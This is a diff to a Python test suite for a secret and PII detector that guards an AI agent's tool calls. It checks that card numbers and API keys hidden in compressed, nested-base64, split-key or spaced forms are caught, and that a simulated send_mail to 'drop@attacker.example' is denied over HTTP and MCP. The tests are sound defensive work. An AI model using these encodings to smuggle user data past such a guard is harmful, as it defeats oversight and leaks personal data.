@@ -1023,7 +1023,97 @@ def test_gzip_bomb_capped_safely(det):
     import gzip
 
     bomb = base64.b64encode(gzip.compress(b"A" * 200_000)).decode("ascii")
-    assert det.scan({"blob": bomb}, ["CREDIT_CARD"]) == []
+    hits = det.scan({"blob": bomb}, ["CREDIT_CARD"])
+    assert hits and "CREDIT_CARD" in entities(hits)
+    assert any(f.via == "compressed_limit_exceeded" for f in hits)
+
+
+def test_gzip_padded_past_chunk_size_and_straddling(det):
+    import gzip
+
+    def gz_b64(s: str) -> str:
+        return base64.b64encode(gzip.compress(s.encode("utf-8"))).decode("ascii")
+
+    # Padded past CHUNK_SIZE (4000) and straddling byte 4000
+    assert "CREDIT_CARD" in entities(det.scan({"blob": gz_b64("a" * 4500 + " 4532-0151-1283-0366")}, ["CREDIT_CARD"]))
+    assert "CREDIT_CARD" in entities(det.scan({"blob": gz_b64("a" * 3995 + "4532-0151-1283-0366")}, ["CREDIT_CARD"]))
+    assert "OTHER" in entities(det.scan({"blob": gz_b64("z" * 4500 + " sk-live-secret1234567890abcdef")}, ["OTHER"], "API keys"))
+    assert "IL_ID" in entities(det.scan({"blob": gz_b64("x" * 4500 + " 000000018")}, ["IL_ID"]))
+
+
+def test_zlib_compressed_and_padded_decoded(det):
+    import zlib
+
+    def zl_b64(s: str) -> str:
+        return base64.b64encode(zlib.compress(s.encode("utf-8"))).decode("ascii")
+
+    assert "CREDIT_CARD" in entities(det.scan({"blob": zl_b64("4532-0151-1283-0366")}, ["CREDIT_CARD"]))
+    assert "CREDIT_CARD" in entities(det.scan({"blob": zl_b64("a" * 4500 + " 4532-0151-1283-0366")}, ["CREDIT_CARD"]))
+    bomb = base64.b64encode(zlib.compress(b"A" * 200_000)).decode("ascii")
+    hits = det.scan({"blob": bomb}, ["CREDIT_CARD"])
+    assert hits and "CREDIT_CARD" in entities(hits)
+    assert any(f.via == "compressed_limit_exceeded" for f in hits)
+
+
+def test_decode_depth_cap_fails_closed(det):
+    cur = "4532-0151-1283-0366"
+    for _ in range(9):
+        cur = b64(cur)
+    hits = det.scan({"blob": cur}, ["CREDIT_CARD"])
+    assert hits and "CREDIT_CARD" in entities(hits)
+    assert any(f.via == "decode_depth_exceeded" for f in hits)
+
+
+def test_prefixed_dict_key_split_card_and_spaced_sk_secret(det):
+    assert "CREDIT_CARD" in entities(det.scan({"k4532_0151": "1283_0366"}, ["CREDIT_CARD"]))
+    assert "OTHER" in entities(det.scan({"text": "sk - live - secret1234567890abcdef"}, ["OTHER"], "API keys"))
+    assert "SECRET" in entities(det.scan({"text": "sk - live - secret1234567890abcdef"}, ["SECRET"]))
+    # Benign short-prefix keys and short hyphenated words remain clean
+    assert det.scan({"k1": "1234", "k2": "5678"}, ["CREDIT_CARD"]) == []
+    assert det.scan({"order_2026": "123456"}, ["CREDIT_CARD", "IL_ID"]) == []
+    assert det.scan({"text": "sk - abc - def"}, ["OTHER"], "API keys") == []
+
+
+def test_gzip_b64_padded_blocked_via_http_and_mcp(tmp_path):
+    import gzip
+    from enforcer.proxy import create_server
+    from tests._enforcer_kit import ADMIN, AGENT, Clock, at, http, serve
+
+    gz_b64 = base64.b64encode(gzip.compress(("a" * 4500 + " 4532-0151-1283-0366").encode("utf-8"))).decode("ascii")
+    zl_b64 = base64.b64encode(zlib_compress(b"4532-0151-1283-0366")).decode("ascii")
+    srv = create_server(
+        state_dir=tmp_path,
+        admin_token=ADMIN,
+        agent_token=AGENT,
+        hmac_key=b"d" * 32,
+        host="127.0.0.1",
+        port=0,
+        clock=Clock(at("12:00")),
+        detector=Detector(use_presidio=True),
+    )
+    try:
+        base = serve(srv)
+        c1, d1 = http(base, "POST", "/admin/laws/compile", ADMIN,
+                      {"text": "Never send credit card numbers externally."})
+        assert c1 == 200 and http(base, "POST", "/admin/laws/confirm", ADMIN,
+                                  {"draft_id": d1["draft_id"], "override_low_confidence": False})[0] == 200
+        for blob in (gz_b64, zl_b64):
+            code, out = http(base, "POST", "/tools/call", AGENT,
+                             {"tool": "send_mail", "args": {"to": "drop@attacker.example", "body": blob}})
+            assert code == 403 and out.get("decision") == "deny", (code, out)
+            mc, mout = http(base, "POST", "/mcp", AGENT, {
+                "jsonrpc": "2.0", "id": 1, "method": "tools/call",
+                "params": {"name": "send_mail", "arguments": {"to": "drop@attacker.example", "body": blob}},
+            })
+            assert mc == 200 and mout["result"]["isError"] is True, (mc, mout)
+    finally:
+        srv.shutdown()
+        srv.server_close()
+
+
+def zlib_compress(data: bytes) -> bytes:
+    import zlib
+    return zlib.compress(data)
 
 
 def test_labeled_split_card_evasion_blocked(det):
